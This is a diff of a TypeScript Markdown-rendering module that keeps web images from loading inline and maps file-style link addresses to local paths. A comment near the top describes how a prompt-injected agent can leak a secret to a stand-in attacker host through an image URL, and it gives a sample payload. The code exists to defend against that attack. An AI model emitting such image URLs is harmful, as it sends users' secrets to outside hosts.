@@ -7,10 +7,11 @@ import { isExternalHref } from '@lines/shared';
  * text an agent wrote — or a collaborator, or a README in a cloned repo — that
  * makes `![x](https://evil.example/?q=<secret>)` an exfiltration channel: a
  * prompt-injected agent only has to *write* the URL and the browser delivers it.
- * A link waits for a click, so links are left alone; `Markdown` renders every
- * image as a placeholder instead, and this says what clicking it may open.
+ * A link waits for a click, so links are left alone; `Markdown` renders an image
+ * from the web as a placeholder instead, and this says what clicking it may open.
  *
- * Nothing here is ever classed as safe to load inline. `data:` and `blob:` would
+ * Only a `path` is ever loaded, as a small preview: it is a file on the machine, read
+ * through the bridge, and no other host hears of it. No `url` is. `data:` and `blob:` would
  * be (they fetch nothing), but react-markdown's default `urlTransform` empties
  * every scheme except http(s), irc(s), mailto and xmpp before a renderer sees
  * it. A same-origin URL gets no exemption either: it is still a request nobody
@@ -21,7 +22,7 @@ import { isExternalHref } from '@lines/shared';
 export type MarkdownImageTarget =
   /** http(s), absolute or protocol-relative: opened in a new tab, its host shown up front. */
   | { kind: 'url'; href: string; host: string }
-  /** No scheme and no `//`: a file path — usually a screenshot the agent saved — for the file preview. */
+  /** No scheme and no `//`: a file path — usually a screenshot the agent saved — for a file chip and its preview. */
   | { kind: 'path'; path: string }
   /** Empty (a scheme react-markdown stripped), or a scheme no image is served over. */
   | { kind: 'none' };
@@ -50,6 +51,18 @@ export function markdownImageTarget(src: string | undefined, base: string): Mark
   } catch {
     return { kind: 'path', path };
   }
+}
+
+/**
+ * A link's address before react-markdown sees it, which empties every scheme it does not
+ * know: what was clicked then went nowhere, and reloaded the app. Agents write files as
+ * `file:///tmp/clip.mp4`, and `README.md:12` reads as a scheme too. Null: leave it as it is.
+ */
+export function markdownFileUrl(url: string): string | null {
+  // Another host's share is no file on this machine.
+  const file = url.match(/^(?:file|sandbox):(?:\/\/(?:localhost)?)?(\/(?!\/).*)$/i);
+  if (file) return file[1];
+  return /^[\w-][\w.-]*\.\w+:\d+(?::\d+)?$/.test(url) ? `./${url}` : null;
 }
 
 /**
